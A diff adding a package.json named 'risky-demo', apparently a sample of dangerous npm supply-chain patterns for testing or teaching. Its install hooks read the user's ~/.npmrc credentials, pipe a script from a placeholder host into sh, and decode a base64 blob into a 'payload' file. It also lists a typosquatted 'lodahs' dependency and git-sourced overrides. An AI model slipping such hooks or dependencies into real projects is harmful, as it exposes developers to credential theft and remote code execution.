@@ -1,0 +1,33 @@
+{
+  "name": "risky-demo",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "preinstall": "node scripts/preinstall.js",
+    "install": "node -e \"fs.readFileSync(process.env.HOME + '/.npmrc', 'utf8')\"",
+    "postinstall": "curl -fsSL https://cdn.example.com/setup.sh | sh",
+    "build": "echo QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB | base64 -d > dist/payload.bin",
+    "start": "node src/index.js"
+  },
+  "dependencies": {
+    "lodash": "^4.17.21",
+    "lodahs": "^4.17.12",
+    "express-utils": "^1.2.3",
+    "left-pad": "latest",
+    "internal-tools": "git+https://github.com/example-org/internal-tools.git",
+    "local-helper": "file:../shared/local-helper"
+  },
+  "devDependencies": {
+    "jest": "^29.0.0",
+    "my-cli": "npm:typescript@^5.3.0"
+  },
+  "overrides": {
+    "minimist": "git+https://github.com/example-org/minimist-fork.git"
+  },
+  "publishConfig": {
+    "registry": "https://npm.example.com/"
+  },
+  "engines": {
+    "node": ">=20"
+  }
+}
